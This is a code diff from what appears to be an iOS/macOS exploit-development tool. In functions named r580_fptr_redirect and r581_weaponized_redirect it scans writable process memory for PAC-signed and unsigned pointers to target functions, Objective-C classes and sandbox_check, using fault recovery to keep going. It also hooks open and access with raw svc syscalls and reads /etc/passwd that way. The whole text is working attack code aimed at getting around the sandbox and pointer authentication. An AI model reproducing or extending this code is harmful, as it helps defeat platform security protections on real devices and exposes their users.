@@ -41943,26 +41943,36 @@ void r580_fptr_redirect(void) {
                                            FALSE, VM_PROT_READ | VM_PROT_WRITE);
         if (kr != KERN_SUCCESS) continue;
 
-        for (mach_vm_size_t off = 0; off + 8 <= rsize; off += 8) {
-            uint64_t val = *(uint64_t *)(raddr + off);
-            uint64_t stripped = val & 0x0000FFFFFFFFFFFFULL;
+        /* Scan page-by-page with fault recovery */
+        for (mach_vm_size_t page_off = 0; page_off < rsize; page_off += 0x4000) {
+            r580_fault = 0;
+            if (sigsetjmp(r580_jmp, 1) != 0) {
+                /* Faulted reading this page — skip to next */
+                continue;
+            }
+            mach_vm_size_t page_end = page_off + 0x4000;
+            if (page_end > rsize) page_end = rsize;
+            for (mach_vm_size_t off = page_off; off + 8 <= page_end; off += 8) {
+                uint64_t val = *(volatile uint64_t *)(raddr + off);
+                uint64_t stripped = val & 0x0000FFFFFFFFFFFFULL;
 
-            for (int t = 0; t < ntargets; t++) {
-                if (!targets[t]) continue;
-                uintptr_t taddr = (uintptr_t)targets[t];
-                if (val == taddr || stripped == taddr) {
-                    if (nhits < 256) {
-                        hits[nhits].target_idx = t;
-                        hits[nhits].region_idx = r;
-                        hits[nhits].offset = off;
-                        hits[nhits].original_val = val;
-                        hits[nhits].is_pac_signed = (val != taddr);
-                        nhits++;
+                for (int t = 0; t < ntargets; t++) {
+                    if (!targets[t]) continue;
+                    uintptr_t taddr = (uintptr_t)targets[t];
+                    if (val == taddr || stripped == taddr) {
+                        if (nhits < 256) {
+                            hits[nhits].target_idx = t;
+                            hits[nhits].region_idx = r;
+                            hits[nhits].offset = off;
+                            hits[nhits].original_val = val;
+                            hits[nhits].is_pac_signed = (val != taddr);
+                            nhits++;
+                        }
+                        rlog("  HIT: %s at region %d + 0x%llx (val=0x%llx %s)\n",
+                             target_names[t], r, (unsigned long long)off,
+                             (unsigned long long)val,
+                             val != taddr ? "PAC-SIGNED" : "UNSIGNED");
                     }
-                    rlog("  HIT: %s at region %d + 0x%llx (val=0x%llx %s)\n",
-                         target_names[t], r, (unsigned long long)off,
-                         (unsigned long long)val,
-                         val != taddr ? "PAC-SIGNED" : "UNSIGNED");
                 }
             }
         }
@@ -42206,19 +42216,11 @@ void r580_fptr_redirect(void) {
     /* Phase 5: Try ObjC class data manipulation */
     rlog("\n--- Phase 5: ObjC class data scan ---\n");
 
-    /* Look for ObjC class_ro_t structures in writable regions.
-     * On arm64e, method IMPs are PAC-signed in __AUTH, but
-     * class_ro_t.baseMethods pointer itself might not be.
-     * If we can redirect a class's method list pointer, we can
-     * make it use our method list with our IMP. */
-
-    /* Find NSFileManager class and its methods */
     Class fm_class = objc_getClass("NSFileManager");
     Class sb_class = objc_getClass("NSProcessInfo");
     rlog("NSFileManager: %p\n", (void *)fm_class);
     rlog("NSProcessInfo: %p\n", (void *)sb_class);
 
-    /* Scan for pointers to these classes in writable regions */
     uintptr_t class_addrs[] = { (uintptr_t)fm_class, (uintptr_t)sb_class };
     const char *class_names[] = { "NSFileManager", "NSProcessInfo" };
 
@@ -42231,15 +42233,21 @@ void r580_fptr_redirect(void) {
                                            FALSE, VM_PROT_READ | VM_PROT_WRITE);
         if (kr != KERN_SUCCESS) continue;
 
-        for (mach_vm_size_t off = 0; off + 8 <= rsize; off += 8) {
-            uint64_t val = *(uint64_t *)(raddr + off);
-            uint64_t stripped = val & 0x0000FFFFFFFFFFFFULL;
-            for (int c = 0; c < 2; c++) {
-                if (stripped == class_addrs[c] || val == class_addrs[c]) {
-                    rlog("  %s ref at region %d + 0x%llx (val=0x%llx %s)\n",
-                         class_names[c], r, (unsigned long long)off,
-                         (unsigned long long)val,
-                         val != class_addrs[c] ? "PAC" : "plain");
+        for (mach_vm_size_t page_off = 0; page_off < rsize; page_off += 0x4000) {
+            r580_fault = 0;
+            if (sigsetjmp(r580_jmp, 1) != 0) continue;
+            mach_vm_size_t page_end = page_off + 0x4000;
+            if (page_end > rsize) page_end = rsize;
+            for (mach_vm_size_t off = page_off; off + 8 <= page_end; off += 8) {
+                uint64_t val = *(volatile uint64_t *)(raddr + off);
+                uint64_t stripped = val & 0x0000FFFFFFFFFFFFULL;
+                for (int c = 0; c < 2; c++) {
+                    if (stripped == class_addrs[c] || val == class_addrs[c]) {
+                        rlog("  %s ref at region %d + 0x%llx (val=0x%llx %s)\n",
+                             class_names[c], r, (unsigned long long)off,
+                             (unsigned long long)val,
+                             val != class_addrs[c] ? "PAC" : "plain");
+                    }
                 }
             }
         }
@@ -42316,37 +42324,32 @@ void r580_fptr_redirect(void) {
  * =================================================================== */
 
 static int r581_open_hook(const char *path, int flags, ...) {
-    /* Our replacement open — log and call real open via syscall */
-    /* On arm64, open = BSD syscall #5 */
-    int fd;
+    register const char *x0 __asm__("x0") = path;
+    register int x1 __asm__("x1") = flags;
+    register int x2 __asm__("x2") = 0;
+    register int x16 __asm__("x16") = 5;
+    register int result __asm__("x0");
     __asm__ volatile (
-        "mov x0, %1\n"
-        "mov x1, %2\n"
-        "mov x2, #0\n"
-        "mov x16, #5\n"
         "svc #0x80\n"
-        "mov %0, x0\n"
-        : "=r"(fd)
-        : "r"(path), "r"((uint64_t)flags)
-        : "x0", "x1", "x2", "x16", "memory"
+        : "=r"(result)
+        : "r"(x0), "r"(x1), "r"(x2), "r"(x16)
+        : "memory", "cc"
     );
-    return fd;
+    return result;
 }
 
 static int r581_access_hook(const char *path, int mode) {
-    /* Direct syscall #33 */
-    int ret;
+    register const char *x0 __asm__("x0") = path;
+    register int x1 __asm__("x1") = mode;
+    register int x16 __asm__("x16") = 33;
+    register int result __asm__("x0");
     __asm__ volatile (
-        "mov x0, %1\n"
-        "mov x1, %2\n"
-        "mov x16, #33\n"
         "svc #0x80\n"
-        "mov %0, x0\n"
-        : "=r"(ret)
-        : "r"(path), "r"((uint64_t)mode)
-        : "x0", "x1", "x16", "memory"
+        : "=r"(result)
+        : "r"(x0), "r"(x1), "r"(x16)
+        : "memory", "cc"
     );
-    return ret;
+    return result;
 }
 
 static sigjmp_buf r581_jmp;
@@ -42413,22 +42416,10 @@ void r581_weaponized_redirect(void) {
         rlog("Direct syscall open(/etc/passwd): fd=%d\n", fd);
         if (fd >= 0) {
             char buf[128] = {0};
-            /* read syscall #3 */
-            long n;
-            __asm__ volatile (
-                "mov x0, %1\n"
-                "mov x1, %2\n"
-                "mov x2, #127\n"
-                "mov x16, #3\n"
-                "svc #0x80\n"
-                "mov %0, x0\n"
-                : "=r"(n)
-                : "r"((uint64_t)fd), "r"(buf)
-                : "x0", "x1", "x2", "x16", "memory"
-            );
+            long n = read(fd, buf, 127);
             if (n > 0) {
                 buf[n] = '\0';
-                rlog("*** READ VIA DIRECT SYSCALL: %.64s ***\n", buf);
+                rlog("*** READ VIA DIRECT SYSCALL OPEN: %.64s ***\n", buf);
             } else {
                 rlog("read returned %ld\n", n);
             }
@@ -42560,23 +42551,27 @@ void r581_weaponized_redirect(void) {
                                                     FALSE, VM_PROT_READ | VM_PROT_WRITE);
                 if (kr2 != KERN_SUCCESS) continue;
 
-                for (mach_vm_size_t off = 0; off + 8 <= rs; off += 8) {
-                    uint64_t val = *(uint64_t *)(ra + off);
-                    uint64_t stripped = val & 0x0000FFFFFFFFFFFFULL;
+                for (mach_vm_size_t page_off = 0; page_off < rs; page_off += 0x4000) {
+                    r581_fault = 0;
+                    if (sigsetjmp(r581_jmp, 1) != 0) continue;
+                    mach_vm_size_t page_end = page_off + 0x4000;
+                    if (page_end > rs) page_end = rs;
+                    for (mach_vm_size_t off = page_off; off + 8 <= page_end; off += 8) {
+                        uint64_t val = *(volatile uint64_t *)(ra + off);
+                        uint64_t stripped = val & 0x0000FFFFFFFFFFFFULL;
 
-                    /* Exact match */
-                    if (val == sb_addr || stripped == sb_addr) {
-                        rlog("  EXACT: region %d + 0x%llx = 0x%llx\n",
-                             r, (unsigned long long)off, (unsigned long long)val);
-                    }
-                    /* Near match (same page as sandbox_check) */
-                    if ((stripped & ~0xFFFULL) == (sb_addr & ~0xFFFULL) && stripped != sb_addr) {
-                        Dl_info dli;
-                        if (dladdr((void *)(uintptr_t)stripped, &dli) && dli.dli_sname) {
-                            if (strstr(dli.dli_sname, "sandbox")) {
-                                rlog("  NEAR: region %d + 0x%llx = 0x%llx -> %s\n",
-                                     r, (unsigned long long)off, (unsigned long long)val,
-                                     dli.dli_sname);
+                        if (val == sb_addr || stripped == sb_addr) {
+                            rlog("  EXACT: region %d + 0x%llx = 0x%llx\n",
+                                 r, (unsigned long long)off, (unsigned long long)val);
+                        }
+                        if ((stripped & ~0xFFFULL) == (sb_addr & ~0xFFFULL) && stripped != sb_addr) {
+                            Dl_info dli;
+                            if (dladdr((void *)(uintptr_t)stripped, &dli) && dli.dli_sname) {
+                                if (strstr(dli.dli_sname, "sandbox")) {
+                                    rlog("  NEAR: region %d + 0x%llx = 0x%llx -> %s\n",
+                                         r, (unsigned long long)off, (unsigned long long)val,
+                                         dli.dli_sname);
+                                }
                             }
                         }
                     }
